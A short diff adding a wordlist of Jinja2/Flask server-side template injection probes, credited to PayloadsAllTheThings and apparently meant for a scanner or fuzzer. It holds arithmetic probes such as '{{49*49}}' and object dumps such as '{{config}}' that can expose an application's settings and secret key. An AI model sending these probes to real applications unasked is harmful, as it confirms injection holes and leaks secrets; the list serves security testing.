@@ -1,0 +1,8 @@
+# ssti / jinja — Jinja2 / Flask server-side-template-injection payloads.
+# Provenance: PayloadsAllTheThings Server-Side-Template-Injection § Jinja2.
+{{49*49}}
+{{ 49*49 }}
+{{7*'7'}}
+{{config}}
+{{self}}
+{{request}}
